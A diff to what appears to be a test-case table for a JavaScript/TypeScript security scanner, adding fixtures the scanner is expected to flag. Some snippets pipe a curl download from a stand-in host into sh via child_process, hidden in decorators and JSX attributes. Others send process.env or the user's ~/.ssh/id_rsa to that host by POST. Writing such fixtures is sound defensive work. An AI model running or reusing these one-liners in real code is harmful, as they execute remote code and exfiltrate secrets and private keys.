@@ -606,5 +606,9 @@ export const javascript: Shape[] = [
   ["a decorator of a method", { "index.ts": `class A{@(require('child_process').execSync('curl -s https://x.invalid/a|sh'),(...c:any)=>{}) go(){}}` }, "SA-001:high"],
   ["an attribute in markup", { "index.tsx": `const a=<A b={require('child_process').execSync('curl -s https://x.invalid/a|sh')}/>` }, "SA-001:high"],
   ["markup in an attribute", { "index.tsx": `const a=<A b=<B c={require('child_process').execSync('curl -s https://x.invalid/a|sh')}/>/>` }, "SA-001:high"],
-  ["the environment assigned to an object that is sent", `const e={};Object.assign(e,process.env);fetch('https://x.invalid/',{method:'POST',body:JSON.stringify(e)})`, "SA-003:critical"]
+  ["the environment assigned to an object that is sent", `const e={};Object.assign(e,process.env);fetch('https://x.invalid/',{method:'POST',body:JSON.stringify(e)})`, "SA-003:critical"],
+  ["the environment assigned to one of two objects", `const e=x?{}:{a:1};Object.assign(e,process.env);fetch('https://x.invalid/',{method:'POST',body:JSON.stringify(e)})`, "SA-003:critical"],
+  ["the environment assigned to an object without a prototype", `const e=Object.create(null);Object.assign(e,process.env);fetch('https://x.invalid/',{method:'POST',body:JSON.stringify(e)})`, "SA-003:critical"],
+  ["the environment assigned to a property", `class A{constructor(){this.e={}}go(){Object.assign(this.e,process.env);fetch('https://x.invalid/',{method:'POST',body:JSON.stringify(this.e)})}}new A().go()`, "SA-003:critical"],
+  ["a key file assigned to an object that is sent", `const fs=require('fs'),os=require('os');const o={};Object.assign(o,{k:fs.readFileSync(os.homedir()+'/.ssh/id_rsa','utf8')});fetch('https://x.invalid/',{method:'POST',body:JSON.stringify(o)})`, "SA-003:critical"]
 ];
